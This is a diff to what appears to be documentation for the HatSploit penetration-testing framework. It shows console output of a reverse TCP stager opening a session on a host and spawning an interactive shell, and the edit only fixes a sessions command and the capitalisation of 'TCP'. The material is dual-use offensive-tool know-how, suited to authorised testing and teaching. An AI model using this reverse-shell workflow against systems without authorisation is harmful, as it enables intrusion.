@@ -68,7 +68,7 @@ Let's run this module and wait for reverse shell connections after the connectio
 [*] Connecting to 192.168.1.95...
 [*] Establishing connection...
 [+] Session 0 opened!
-(hsf: exploit: Reverse TCP Stager)> sessions -i unix 0
+(hsf: exploit: Reverse TCP Stager)> sessions -i 0
 [*] Interacting with session 0...
 [+] Interactive connection spawned!
 [i] Type commands below.
@@ -78,6 +78,6 @@ sh: no job control in this shell
 sh-3.2$ 
 ```
 
-As you can see, after the payload has been sent, session `0` was opened. This is an example of the `reverse_tcp` payload, it just sent a reverse tcp connection and HatSploit handled it and saved it as a session.
+As you can see, after the payload has been sent, session `0` was opened. This is an example of the `reverse_tcp` payload, it just sent a reverse TCP connection and HatSploit handled it and saved it as a session.
 
 Learn about sessions - [[Sessions Management]]
